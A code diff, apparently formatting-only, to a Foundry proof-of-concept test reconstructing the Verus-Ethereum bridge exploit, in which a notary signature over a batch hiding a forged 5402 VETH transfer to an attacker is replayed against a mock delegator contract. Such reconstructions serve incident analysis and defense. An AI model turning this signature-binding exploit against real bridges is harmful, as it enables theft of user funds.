@@ -7,15 +7,15 @@ import "../src/MockVerusDelegator.sol";
 /**
  * @title VerusBridgePoC
  * @notice Verus-Ethereum bridge "True Proof, Fake Withdrawal" PoC
- * 
+ *
  * Based on BitJungle analysis + Bridgekeeper source reverse engineering
- * 
+ *
  * Attack: Signature Domain Separation -> notary sigs verified but not bound to specific tx data
  * Result: $11.58M (5402 VETH) drained
  */
 contract VerusBridgePoC is Test {
     MockVerusDelegator delegator;
-    
+
     uint256 notary1Pk = 0xABCD1234;
     uint256 notary2Pk = 0x5678EF90;
     address notary1 = vm.addr(notary1Pk);
@@ -41,7 +41,7 @@ contract VerusBridgePoC is Test {
         // Step 1: Legitimate notarization (small: 10 VETH)
         bytes memory legitData = abi.encode(victim, uint256(10 ether), uint256(0x1234));
         bytes32 legitHash = keccak256(legitData);
-        
+
         (uint8 v, bytes32 r, bytes32 s) = vm.sign(notary1Pk, legitHash);
 
         uint8[] memory vs = new uint8[](1);
@@ -49,8 +49,12 @@ contract VerusBridgePoC is Test {
         bytes32[] memory ss = new bytes32[](1);
         uint32[] memory heights = new uint32[](1);
         address[] memory addrs = new address[](1);
-        
-        vs[0] = v; rs[0] = r; ss[0] = s; heights[0] = 20800000; addrs[0] = notary1;
+
+        vs[0] = v;
+        rs[0] = r;
+        ss[0] = s;
+        heights[0] = 20800000;
+        addrs[0] = notary1;
 
         bytes memory encodedData = abi.encode(vs, rs, ss, heights, addrs);
         bytes32 exportTxid = legitHash;
@@ -67,7 +71,7 @@ contract VerusBridgePoC is Test {
         // Scenario A: abi.encode collision -> same hash but different semantic meaning
         // Scenario B: msgHash not bound to specific contract/chain -> cross-chain replay
         // Scenario C: duplicate txid with different import params -> replay with different effect
-        // 
+        //
         // Most likely: setLatestData() saves txid -> submitImports() reads txid
         // If txid is reused across different serializedNotarization data,
         // the contract can be tricked into accepting fake state
@@ -78,7 +82,7 @@ contract VerusBridgePoC is Test {
 
         // Check if hash collision exists in abi.encode
         bool hasCollision = (forgedHash == legitHash);
-        
+
         if (hasCollision) {
             console.log(unicode"[CRITICAL] Hash collision! Same sig can authorize both transfers");
         }
@@ -88,7 +92,7 @@ contract VerusBridgePoC is Test {
         // The actual vulnerability is more subtle:
         // In the Verus bridge, the notarization data contains MULTIPLE transfers
         // The signature covers ALL transfers in a batch
-        // 
+        //
         // If the proof verification doesn't enforce that ALL transfers
         // are included in submitImports(), an attacker can:
         // 1. Submit a batch with 1 legit + 5402 forged transfers
@@ -100,14 +104,17 @@ contract VerusBridgePoC is Test {
 
         // Simulate batch with 1 legit + 1 forged transfer
         bytes memory batchData = abi.encode(
-            abi.encode(victim, uint256(10 ether)),      // legit transfer
-            abi.encode(attacker, uint256(5402 ether))    // forged transfer (hidden)
+            abi.encode(victim, uint256(10 ether)), // legit transfer
+            abi.encode(attacker, uint256(5402 ether)) // forged transfer (hidden)
         );
         bytes32 batchHash = keccak256(batchData);
-        
+
         // Notary signs the batch (thinks it's just 10 VETH)
         (v, r, s) = vm.sign(notary1Pk, batchHash);
-        vs[0] = v; rs[0] = r; ss[0] = s; addrs[0] = notary1;
+        vs[0] = v;
+        rs[0] = r;
+        ss[0] = s;
+        addrs[0] = notary1;
         encodedData = abi.encode(vs, rs, ss, heights, addrs);
 
         // submit batch
